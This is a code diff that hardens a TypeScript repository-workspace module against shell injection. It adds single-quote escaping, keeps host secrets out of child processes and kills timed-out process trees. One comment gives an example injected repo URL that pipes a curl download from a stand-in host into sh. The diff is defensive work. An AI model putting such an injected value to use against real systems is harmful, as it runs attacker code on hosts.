@@ -1,6 +1,8 @@
 import { spawn } from "node:child_process";
 import fs from "node:fs/promises";
 import path from "node:path";
+import { childEnv } from "@/lib/child-env";
+import { killProcessTree } from "@/lib/process-tree";
 
 /**
  * Repository workspaces.
@@ -45,6 +47,21 @@ function toPosix(p: string): string {
   return p.replace(/\\/g, "/");
 }
 
+/**
+ * Quote a value for safe embedding in a `bash -lc` command string.
+ *
+ * JSON.stringify looks like it quotes shell arguments, but it produces a
+ * *double*-quoted string, and bash still expands `$(...)`, backticks and
+ * `$VAR` inside double quotes. A repoUrl of
+ * `https://x/y.git$(curl evil.sh|sh)` runs that curl on the host even though
+ * the whole thing was JSON.stringify'd first. Single quotes suppress every
+ * form of shell expansion; the only thing they cannot contain literally is a
+ * single quote, which is closed, escaped, and reopened around itself.
+ */
+export function sh(value: string): string {
+  return `'${value.replace(/'/g, `'\\''`)}'`;
+}
+
 export function truncate(text: string, max = MAX_OUTPUT): string {
   if (text.length <= max) return text;
   return (
@@ -79,11 +96,15 @@ export function run(
       // Extra vars are for passing a secret to a child without putting it in
       // argv, where every process on the machine could read it.
       env: {
-        ...process.env,
+        // The repository's scripts are not Pixe's: none of Pixe's keys,
+        // tokens or database - see src/lib/child-env.ts.
+        ...childEnv(),
         GIT_TERMINAL_PROMPT: "0",
         CI: "1",
         ...opts?.env,
       },
+      // No console window per command (desktop heap; see src/lib/child-env.ts).
+      windowsHide: true,
     });
 
     let stdout = "";
@@ -93,7 +114,8 @@ export function run(
     const timer = setTimeout(() => {
       if (settled) return;
       settled = true;
-      child.kill();
+      // The whole tree: killing bash alone leaves the command it ran running.
+      killProcessTree(child.pid);
       resolve({
         stdout: truncate(stdout),
         stderr: truncate(stderr + `\n[command timed out after ${timeoutMs}ms]`),
@@ -185,9 +207,7 @@ export async function openRepoWorkspace(input: {
     const parent: RepoWorkspace = { ...ws, dir: ROOT, posixDir: toPosix(ROOT) };
     const cloned = await run(
       parent,
-      `git clone --depth 50 ${JSON.stringify(input.repoUrl)} ${JSON.stringify(
-        input.projectId
-      )}`,
+      `git clone --depth 50 ${sh(input.repoUrl)} ${sh(input.projectId)}`,
       { timeoutMs: 300_000 }
     );
     if (cloned.exitCode !== 0) {
@@ -209,7 +229,7 @@ export async function openRepoWorkspace(input: {
      * never set - where the clone lands on a detached HEAD with an empty
      * working tree, and every tool that follows sees no files at all.
      */
-    const onBase = await run(ws, `git checkout ${JSON.stringify(baseBranch)}`);
+    const onBase = await run(ws, `git checkout ${sh(baseBranch)}`);
     if (onBase.exitCode !== 0) {
       const head = await run(ws, `git rev-parse --abbrev-ref HEAD`);
       console.warn(
@@ -229,7 +249,7 @@ export async function openRepoWorkspace(input: {
 export async function commitsAhead(ws: RepoWorkspace): Promise<number> {
   const base = await baseRef(ws);
   if (base === "HEAD") return 0;
-  const res = await run(ws, `git rev-list --count ${base}..HEAD`);
+  const res = await run(ws, `git rev-list --count ${sh(base)}..HEAD`);
   const n = Number(res.stdout.trim());
   return Number.isFinite(n) ? n : 0;
 }
@@ -248,12 +268,12 @@ export async function isClean(ws: RepoWorkspace): Promise<boolean> {
  */
 async function baseRef(ws: RepoWorkspace): Promise<string> {
   const remote = `origin/${ws.baseBranch}`;
-  const has = await run(ws, `git rev-parse --verify --quiet ${remote}`);
+  const has = await run(ws, `git rev-parse --verify --quiet ${sh(remote)}`);
   if (has.exitCode === 0 && has.stdout.trim()) return remote;
 
   const local = await run(
     ws,
-    `git rev-parse --verify --quiet ${JSON.stringify(ws.baseBranch)}`
+    `git rev-parse --verify --quiet ${sh(ws.baseBranch)}`
   );
   return local.exitCode === 0 && local.stdout.trim() ? ws.baseBranch : "HEAD";
 }
@@ -271,7 +291,7 @@ async function baseRef(ws: RepoWorkspace): Promise<string> {
 export async function getDiff(ws: RepoWorkspace): Promise<string> {
   await run(ws, `git add -A`);
   const base = await baseRef(ws);
-  const res = await run(ws, `git diff ${base} --`);
+  const res = await run(ws, `git diff ${sh(base)} --`);
   return res.stdout;
 }
 
@@ -279,7 +299,7 @@ export async function getDiff(ws: RepoWorkspace): Promise<string> {
 export async function getChangedFiles(ws: RepoWorkspace): Promise<string[]> {
   await run(ws, `git add -A`);
   const base = await baseRef(ws);
-  const res = await run(ws, `git diff ${base} --name-only --`);
+  const res = await run(ws, `git diff ${sh(base)} --name-only --`);
   return res.stdout
     .split("\n")
     .map((l) => l.trim())
@@ -434,7 +454,7 @@ export async function runIntegrationChecks(
   //    test locally and still be unlandable, which is what the user sees.
   const fetched = await run(
     ws,
-    `git fetch --depth 50 origin ${ws.baseBranch}`,
+    `git fetch --depth 50 origin ${sh(ws.baseBranch)}`,
     { timeoutMs: 120_000 }
   );
   if (fetched.exitCode !== 0) {
@@ -595,10 +615,15 @@ export async function pushBranch(
      * Pushed by ref rather than HEAD, so a branch that is not checked out can
      * still be published. For the current branch the two are the same commit.
      */
+    /*
+     * Branch names are agent- or user-supplied and git's ref-name rules do not
+     * forbid `$`, backticks or parens, so the refspec is quoted exactly like
+     * any other value embedded in a shell command - not just the remote URL.
+     */
+    const ref = sh(`refs/heads/${branch}`);
     const res = await run(
       ws,
-      `git push ${JSON.stringify(target)} ` +
-        `refs/heads/${branch}:refs/heads/${branch}`,
+      `git push ${sh(target)} ${ref}:${ref}`,
       { timeoutMs: 300_000, env }
     );
 
@@ -662,6 +687,41 @@ const baselinePath = (ws: RepoWorkspace) =>
   path.join(ws.dir, ".git", BASELINE_FILE);
 
 /** What this repository uses to check itself, in the order worth running. */
+export type PackageManager = "npm" | "pnpm" | "yarn" | "bun";
+
+const exists = (ws: RepoWorkspace, f: string) =>
+  fs
+    .access(resolveInRepo(ws, f))
+    .then(() => true)
+    .catch(() => false);
+
+/**
+ * The package manager this repository actually uses, from its lockfile.
+ *
+ * Running `npm install` in a pnpm or yarn repository ignores its lockfile,
+ * resolves different versions, and can produce failures - or passes - the
+ * project's own tooling never would. If the lockfile's manager is not
+ * installed on this machine, npm is used and the report says so.
+ */
+export async function detectPackageManager(ws: RepoWorkspace): Promise<{ manager: PackageManager; fallback?: string }> {
+  const declared: PackageManager | null = (await exists(ws, "pnpm-lock.yaml"))
+    ? "pnpm"
+    : (await exists(ws, "yarn.lock"))
+      ? "yarn"
+      : (await exists(ws, "bun.lockb")) || (await exists(ws, "bun.lock"))
+        ? "bun"
+        : null;
+  if (!declared) return { manager: "npm" };
+  const available = await run(ws, `command -v ${declared}`, { timeoutMs: 10_000 }).catch(() => null);
+  if (available && available.exitCode === 0) return { manager: declared };
+  return { manager: "npm", fallback: `this repository uses ${declared}, which is not installed here; npm was used instead` };
+}
+
+const scriptCommand = (pm: PackageManager, script: string) =>
+  script === "test"
+    ? `${pm} test${pm === "npm" ? " --silent" : ""}`
+    : `${pm} run ${script}${pm === "npm" ? " --silent" : ""}`;
+
 export async function detectCheckCommands(
   ws: RepoWorkspace
 ): Promise<string[]> {
@@ -670,13 +730,14 @@ export async function detectCheckCommands(
   try {
     const pkg = JSON.parse(await readRepoFile(ws, "package.json"));
     const scripts: Record<string, string> = pkg.scripts ?? {};
+    const { manager } = await detectPackageManager(ws);
     if (scripts.test && !/no test specified/i.test(scripts.test)) {
-      commands.push("npm test --silent");
+      commands.push(scriptCommand(manager, "test"));
     }
-    if (scripts.lint) commands.push("npm run lint --silent");
-    if (scripts.typecheck) commands.push("npm run typecheck --silent");
+    if (scripts.lint) commands.push(scriptCommand(manager, "lint"));
+    if (scripts.typecheck) commands.push(scriptCommand(manager, "typecheck"));
     if (!commands.length && scripts.build) {
-      commands.push("npm run build --silent");
+      commands.push(scriptCommand(manager, "build"));
     }
   } catch {
     // not a node project
@@ -702,7 +763,7 @@ async function ensureDependencies(
   ws: RepoWorkspace,
   commands: string[]
 ): Promise<void> {
-  if (!commands.some((c) => c.startsWith("npm"))) return;
+  if (!commands.some((c) => /^(npm|pnpm|yarn|bun)\b/.test(c))) return;
 
   const installed = await fs
     .access(resolveInRepo(ws, "node_modules"))
@@ -710,11 +771,18 @@ async function ensureDependencies(
     .catch(() => false);
   if (installed) return;
 
-  const lock = await fs
-    .access(resolveInRepo(ws, "package-lock.json"))
-    .then(() => true)
-    .catch(() => false);
-  await run(ws, lock ? "npm ci" : "npm install", { timeoutMs: 600_000 });
+  const { manager } = await detectPackageManager(ws);
+  const install =
+    manager === "pnpm"
+      ? "pnpm install --frozen-lockfile"
+      : manager === "yarn"
+        ? "yarn install --frozen-lockfile"
+        : manager === "bun"
+          ? "bun install --frozen-lockfile"
+          : (await exists(ws, "package-lock.json"))
+            ? "npm ci"
+            : "npm install";
+  await run(ws, install, { timeoutMs: 600_000 });
 }
 
 export async function runCheckCommands(
@@ -771,7 +839,7 @@ export async function ensureBaseline(
    * behaves as it did before - strict, occasionally unfair, never wrong in
    * the dangerous direction.
    */
-  const ahead = await run(ws, `git rev-list --count ${JSON.stringify(ws.baseBranch)}..HEAD`);
+  const ahead = await run(ws, `git rev-list --count ${sh(ws.baseBranch)}..HEAD`);
   if (ahead.exitCode !== 0 || ahead.stdout.trim() !== "0") return null;
 
   const commands = await detectCheckCommands(ws);
